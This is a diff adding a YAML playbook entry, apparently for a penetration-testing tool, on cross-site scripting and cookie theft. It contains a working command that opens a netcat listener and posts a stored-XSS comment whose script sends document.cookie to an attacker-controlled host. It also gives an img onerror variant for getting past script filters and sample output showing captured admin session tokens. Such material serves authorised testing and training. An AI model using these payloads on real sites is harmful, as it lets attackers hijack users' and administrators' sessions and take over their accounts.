@@ -1,0 +1,30 @@
+id: xss
+title: Cross-Site Scripting (XSS) & Cookie Stealing
+category: web
+description: Methodology for Reflected and Stored XSS. Covers payload execution verification, bypassing script filters, and capturing administrator session cookies with Netcat listener.
+triggers:
+  ports:
+    - 80
+    - 443
+    - 8000
+    - 8080
+    - 8443
+    - 8978
+tags:
+  - xss
+  - cookie-stealing
+  - javascript
+  - web
+techniques:
+  - id: xss-cookie-stealer
+    title: Session Cookie Exfiltration Payload
+    phase: exploitation
+    purpose: Inject JavaScript that sends the authenticated user or admin session cookies back to your Kali listener.
+    commands:
+      - cmd: nc -lvnp 8000 & curl -s -X POST -d "comment=<script>fetch('http://{{LHOST|10.10.14.2}}:8000/?c='+document.cookie)</script>" "{{TARGET_URL}}/comment.php"
+    expectedOutput:
+      - '[Listener 8000] GET /?c=PHPSESSID=9a8fbc...; admin_session=eyJhb...'
+    commonMistakes:
+      - 'If `<script>` tags are stripped, use image event handler: `<img src=x onerror="fetch(''http://{{LHOST}}:8000/?c=''+document.cookie)">`.'
+    references:
+      - https://portswigger.net/web-security/cross-site-scripting
